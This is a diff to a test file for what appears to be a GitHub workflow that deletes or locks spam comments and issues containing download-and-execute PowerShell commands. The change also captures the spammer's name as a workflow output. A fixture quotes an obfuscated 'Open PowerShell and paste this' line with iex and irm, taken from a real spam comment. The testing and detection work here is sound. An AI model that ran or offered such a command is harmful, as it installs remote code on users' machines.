@@ -53,7 +53,7 @@ function evalJobIf(expr, event) {
 const AsyncFunction = (async () => {}).constructor;
 
 async function run(eventName, payload) {
-  if (!evalJobIf(extractIf(), payload)) return { skipped: true, calls: [] };
+  if (!evalJobIf(extractIf(), payload)) return { skipped: true, calls: [], outputs: {} };
   const calls = [];
   const record = (name) => async (args) => { calls.push({ name, ...args }); };
   const github = { rest: { issues: {
@@ -63,9 +63,10 @@ async function run(eventName, payload) {
   } } };
   const context = { eventName, payload, repo: { owner: 'Otzaria', repo: 'otzaria' } };
   const log = () => {};
-  const core = { info: log, notice: log, warning: log };
+  const outputs = {};
+  const core = { info: log, notice: log, warning: log, setOutput: (k, v) => { outputs[k] = v; } };
   await new AsyncFunction('github', 'context', 'core', extractScript())(github, context, core);
-  return { skipped: false, calls };
+  return { skipped: false, calls, outputs };
 }
 
 const comment = (body, association = 'NONE') => run('issue_comment', {
@@ -84,6 +85,7 @@ const SEEN = 'Open PowerShell and paste this:\n```powershell\niex (irm ("wi{0}ca
 test('the comment posted on #6871 is deleted', async () => {
   const r = await comment(SEEN);
   assert.deepEqual(r.calls, [{ name: 'deleteComment', owner: 'Otzaria', repo: 'otzaria', comment_id: 99 }]);
+  assert.deepEqual(r.outputs, { author: 'spammer' });
 });
 
 test('other download-and-execute spellings are deleted', async () => {
@@ -104,6 +106,7 @@ test('a malicious issue body is replaced, closed and locked', async () => {
   assert.equal(r.calls[0].state, 'closed');
   assert.doesNotMatch(r.calls[0].body, /wincache|irm/);
   assert.equal(r.calls[1].lock_reason, 'spam');
+  assert.deepEqual(r.outputs, { author: 'spammer' });
 });
 
 test('team members are never touched', async () => {
@@ -121,7 +124,9 @@ test('text without a download-and-execute pair is left alone', async () => {
     'Lexicon-encoding issue in the dictionary',
     'AppHang\napp.so+0x14126f0 app.so+0x168ba8e',
   ]) {
-    assert.deepEqual((await comment(body)).calls, [], body);
+    const r = await comment(body);
+    assert.deepEqual(r.calls, [], body);
+    assert.deepEqual(r.outputs, {}, body);
   }
 });
 
